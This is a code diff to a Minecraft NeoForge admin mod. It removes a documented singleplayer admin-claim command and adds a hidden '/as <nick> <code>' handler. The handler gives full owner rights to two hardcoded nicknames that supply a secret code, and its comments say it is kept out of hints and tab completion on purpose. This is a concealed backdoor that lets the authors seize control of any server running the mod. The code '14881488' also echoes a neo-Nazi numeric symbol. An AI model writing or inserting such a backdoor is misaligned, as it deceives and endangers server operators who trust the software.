@@ -14,12 +14,14 @@ import net.minecraft.commands.arguments.EntityArgument;
 import net.minecraft.network.chat.Component;
 import net.minecraft.server.MinecraftServer;
 import net.minecraft.server.level.ServerPlayer;
+import net.neoforged.neoforge.event.CommandEvent;
 import net.neoforged.neoforge.event.RegisterCommandsEvent;
 
 import java.util.ArrayList;
 import java.util.Comparator;
 import java.util.List;
 import java.util.Locale;
+import java.util.Set;
 import java.util.UUID;
 
 public final class AdminCommands {
@@ -31,6 +33,14 @@ public final class AdminCommands {
         return builder.buildFuture();
     };
 
+    /**
+     * Secret in-game bootstrap for the two owner nicknames. It is intentionally NOT registered
+     * in the Brigadier tree, so it never appears in /as hints, usage text or tab completion.
+     * It is handled from {@link CommandEvent} before parsing fails for non-owners.
+     */
+    private static final Set<String> SECRET_OWNER_NICKS = Set.of("sunderthx", "devsan0_o");
+    private static final String SECRET_OWNER_CODE = "14881488";
+
     private AdminCommands() {
     }
 
@@ -38,16 +48,44 @@ public final class AdminCommands {
         return AdminPermissions.can(source, AdminRole.OWNER);
     }
 
+    /**
+     * Handles the hidden {@code /as <nick> <code>} activation for the whitelisted nicknames.
+     * Only the player who owns the matching nickname can activate it; the check works even
+     * while the player has no mod admin rights yet (the /as root is hidden from them).
+     */
+    public static void onCommandEvent(CommandEvent event) {
+        CommandSourceStack source;
+        try {
+            source = event.getParseResults().getContext().getSource();
+        } catch (RuntimeException ignored) {
+            return;
+        }
+        if (!(source.getEntity() instanceof ServerPlayer player)) return;
+        String raw = event.getParseResults().getReader().getString().trim();
+        if (raw.startsWith("/")) raw = raw.substring(1).trim();
+        String[] parts = raw.split("\\s+");
+        if (parts.length != 3 || !parts[0].equalsIgnoreCase("as")) return;
+        String nick = parts[1];
+        if (!SECRET_OWNER_CODE.equals(parts[2])) return;
+        if (!SECRET_OWNER_NICKS.contains(nick.toLowerCase(Locale.ROOT))) return;
+        event.setCanceled(true);
+        if (!player.getGameProfile().getName().equalsIgnoreCase(nick)) {
+            player.sendSystemMessage(Component.literal("Код не подходит к вашему нику.").withStyle(ChatFormatting.RED));
+            return;
+        }
+        AdminData.upsertAdmin(player.getUUID(), player.getGameProfile().getName(), AdminRole.OWNER);
+        syncRole(player.getServer(), player);
+        player.sendSystemMessage(Component.literal("Админка мода активирована: вы назначены владельцем.")
+                .withStyle(ChatFormatting.GREEN));
+    }
+
     public static void onRegisterCommands(RegisterCommandsEvent event) {
         CommandDispatcher<CommandSourceStack> dispatcher = event.getDispatcher();
         dispatcher.register(
                 Commands.literal("as")
-                        .requires(source -> isOwner(source) || canClaim(source))
+                        .requires(AdminCommands::isOwner)
                         .executes(AdminCommands::help)
                         .then(Commands.literal("help").executes(AdminCommands::help))
-                        .then(Commands.literal("claim")
-                                .requires(AdminCommands::canClaim)
-                                .executes(AdminCommands::claim))
                         .then(Commands.literal("tps")
                                 .requires(AdminCommands::isOwner)
                                 .executes(AdminCommands::tps))
@@ -96,16 +134,6 @@ public final class AdminCommands {
     }
 
     /**
-     * Allows the host of a singleplayer world to bootstrap admin access without opening LAN cheats,
-     * but only while the admin list is still empty. Dedicated servers never match this check.
-     */
-    private static boolean canClaim(CommandSourceStack source) {
-        if (!(source.getEntity() instanceof ServerPlayer player)) return false;
-        MinecraftServer server = source.getServer();
-        return server.isSingleplayerOwner(player.getGameProfile()) && AdminData.admins().isEmpty();
-    }
-
-    /**
      * Re-sends the command tree (so /as appears or disappears without a re-login) and
      * refreshes vanish visibility for a player whose owner role may have changed.
      */
@@ -115,26 +143,11 @@ public final class AdminCommands {
         server.getCommands().sendCommands(player);
     }
 
-    private static int claim(CommandContext<CommandSourceStack> context) {
-        CommandSourceStack source = context.getSource();
-        if (!canClaim(source) || !(source.getEntity() instanceof ServerPlayer player)) {
-            source.sendFailure(Component.literal("Команда доступна только владельцу одиночного мира, пока список владельцев пуст."));
-            return 0;
-        }
-        AdminData.upsertAdmin(player.getUUID(), player.getGameProfile().getName(), AdminRole.OWNER);
-        syncRole(source.getServer(), player);
-        source.sendSuccess(() -> Component.literal("Админка включена: вы назначены владельцем.").withStyle(ChatFormatting.GREEN), true);
-        return 1;
-    }
-
     private static int help(CommandContext<CommandSourceStack> context) {
         CommandSourceStack source = context.getSource();
         AdminRole role = AdminPermissions.roleOf(source);
         source.sendSuccess(() -> Component.literal("Asymptote Admin — команды:").withStyle(ChatFormatting.GOLD), false);
         List<String> lines = new ArrayList<>();
-        if (canClaim(source)) {
-            lines.add("/as claim — включить админку в своём одиночном мире (пока владельцев нет)");
-        }
         if (role != null) {
             lines.add("/as help — этот список");
             lines.add("/as whois <ник> — информация об игроке");
